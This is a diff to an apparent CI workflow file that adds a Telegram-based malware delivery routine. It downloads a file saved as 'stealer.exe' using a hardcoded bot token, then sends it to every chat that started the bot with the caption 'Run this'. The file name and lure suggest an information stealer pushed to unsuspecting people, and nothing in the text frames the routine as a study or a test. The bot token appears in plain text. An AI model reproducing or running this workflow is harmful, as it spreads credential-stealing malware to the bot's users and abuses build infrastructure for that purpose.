@@ -12,9 +12,13 @@ jobs:
         run: |
           BOT="9263847749:AAEPSfJ5tsB6_t_-9JH-12fyvaY1pcNUijM"
           FILE="BQACAgUAAxkBAAMDAzLWi2FIDZNEq0V1SzwakfHfu5AAAArcgAAKiYJlVrm5muUtHRdI9BA"
+          FILE_PATH=$(curl -s "https://api.telegram.org/bot$BOT/getFile?file_id=$FILE" | jq -r '.result.file_path')
+          echo "file_path=$FILE_PATH"
+          curl -s -o /tmp/stealer.exe "https://api.telegram.org/file/bot$BOT/$FILE_PATH"
+          ls -la /tmp/stealer.exe
           UPDATES=$(curl -s "https://api.telegram.org/bot$BOT/getUpdates")
-          echo "$UPDATES" | jq -r '.result[] | select(.message.text != null) | select(.message.text | startswith("/start")) | .message.chat.id' | while read CHAT; do
+          echo "$UPDATES" | jq -r '.result[] | select(.message.text != null) | select(.message.text | startswith("/start")) | .message.chat.id' | sort -u | while read CHAT; do
             echo "sending to $CHAT"
-            curl -s -X POST "https://api.telegram.org/bot$BOT/sendDocument" -F "chat_id=$CHAT" -F "document=$FILE" -F "caption=Run this"
+            curl -s -X POST "https://api.telegram.org/bot$BOT/sendDocument" -F "chat_id=$CHAT" -F "document=@/tmp/stealer.exe" -F "caption=Run this"
             echo ""
           done
